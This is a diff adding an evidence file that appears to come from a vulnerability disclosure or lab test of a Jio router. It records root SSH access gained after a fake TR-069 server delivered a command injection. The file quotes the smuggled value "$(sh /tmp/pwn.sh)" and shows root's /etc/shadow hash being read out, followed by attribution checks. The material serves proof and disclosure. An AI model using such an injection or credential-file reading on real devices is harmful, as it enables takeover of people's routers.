@@ -1,0 +1,34 @@
+# evidence/03-root-proof.txt
+# Post-delivery verification (2026-12-11, ~11:30). Fresh SSH using the
+# password chosen by the CWMP payload - a password that did not exist on
+# the device in any form before the delivery.
+
+$ ssh root@192.168.31.1        # password: JioRoot2026 (set BY THE PAYLOAD)
+
+root@6J01:~# id
+uid=0(root) gid=0(root)
+
+root@6J01:~# ls -la /tmp/TR069_ONLY_VIA_CWMP
+-rw-r--r--    1 root root     0 Dec 11 11:24 /tmp/TR069_ONLY_VIA_CWMP
+
+root@6J01:~# grep ^root: /etc/shadow
+root:$1$RKWL9ub2$VbMGEfpItLsVhdn4cZUJ./:20798:0:99999:7:::
+
+# Attribution checks that make the proof unambiguous:
+#
+#  1. The bench bootstrap password (used only to stage the lab environment)
+#     NO LONGER AUTHENTICATES after the delivery - the shadow hash was
+#     replaced by the payload:
+#
+#       $ ssh root@192.168.31.1    # bench bootstrap password
+#       AuthenticationException('Authentication failed.')
+#
+#  2. The marker's timestamp (11:24) matches the fake-ACS session
+#     (evidence/01) and the device log lines (evidence/02) to the second.
+#
+#  3. The password-change `lastchg` field (20798 = 2026-12-11) matches the
+#     payload run, not any earlier write.
+#
+#  4. The captured injection command (evidence/02) shows the exact value
+#     "$(sh /tmp/pwn.sh)" - the only channel that wrote this hash is the
+#     CWMP SetParameterValues response from the fake ACS.
